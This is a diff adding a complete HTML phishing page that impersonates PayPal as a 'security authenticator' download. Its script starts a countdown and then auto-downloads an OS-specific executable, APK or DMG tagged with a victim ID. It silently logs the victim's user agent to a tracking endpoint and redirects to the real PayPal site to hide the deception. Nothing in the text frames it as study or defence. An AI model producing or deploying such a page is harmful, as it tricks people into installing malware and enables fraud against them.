@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Enhanced Security - PayPal</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f5f5f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .download-container {
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 500px;
+            width: 90%;
+        }
+        .security-badge {
+            background: #d4edda;
+            color: #155724;
+            padding: 10px 20px;
+            border-radius: 20px;
+            display: inline-block;
+            margin: 20px 0;
+            font-weight: bold;
+        }
+        .download-btn {
+            background: #0070ba;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 18px;
+            margin: 20px 0;
+            transition: background 0.3s;
+        }
+        .download-btn:hover {
+            background: #005ea6;
+        }
+        .features {
+            text-align: left;
+            margin: 20px 0;
+        }
+        .features li {
+            margin: 10px 0;
+            list-style: none;
+            padding-left: 25px;
+            position: relative;
+        }
+        .features li:before {
+            content: "✓";
+            color: #28a745;
+            position: absolute;
+            left: 0;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="download-container">
+        <h2>Enhanced Security Required</h2>
+        <div class="security-badge">🔒 Official PayPal Security</div>
+        
+        <p>To protect your account from unauthorized access, install our security authenticator.</p>
+        
+        <div class="features">
+            <li>Real-time transaction monitoring</li>
+            <li>Advanced fraud detection</li>
+            <li>Encrypted communication</li>
+            <li>24/7 account protection</li>
+        </div>
+        
+        <p><strong>File size: 512KB • Windows/Mac/Android compatible</strong></p>
+        
+        <button class="download-btn" onclick="downloadSecurityApp()">
+            Download & Install Security App
+        </button>
+        
+        <p style="font-size: 12px; color: #666; margin-top: 20px;">
+            The download will start automatically. Run the file to complete verification.
+        </p>
+        
+        <div id="countdown" style="margin-top: 20px; font-size: 14px; color: #0070ba;"></div>
+    </div>
+
+    <script>
+        let countdown = 5;
+        const countdownElement = document.getElementById('countdown');
+        
+        function updateCountdown() {
+            countdownElement.textContent = `Download will start in ${countdown} seconds...`;
+            countdown--;
+            
+            if (countdown < 0) {
+                downloadSecurityApp();
+            } else {
+                setTimeout(updateCountdown, 1000);
+            }
+        }
+        
+        function downloadSecurityApp() {
+            const victimId = new URLSearchParams(window.location.search).get('vid');
+            
+            // Determine OS and download appropriate file
+            const userAgent = navigator.userAgent.toLowerCase();
+            let downloadUrl = '';
+            
+            if (userAgent.includes('win')) {
+                downloadUrl = '/downloads/PayPal_Authenticator.exe';
+            } else if (userAgent.includes('mac')) {
+                downloadUrl = '/downloads/PayPal_Security.dmg';
+            } else {
+                downloadUrl = '/downloads/PayPal_Protector.apk';
+            }
+            
+            // Add victim ID to track installations
+            downloadUrl += '?vid=' + victimId;
+            
+            // Create invisible download link
+            const link = document.createElement('a');
+            link.href = downloadUrl;
+            link.download = '';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            
+            // Log download attempt
+            fetch('/api/log-download', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    victimId,
+                    userAgent: navigator.userAgent,
+                    timestamp: new Date().toISOString(),
+                    downloadUrl
+                })
+            }).catch(() => {}); // Silent fail
+            
+            // Redirect to real PayPal after download
+            setTimeout(() => {
+                window.location.href = 'https://www.paypal.com';
+            }, 3000);
+        }
+        
+        // Start auto-download countdown
+        updateCountdown();
+    </script>
+</body>
+</html>
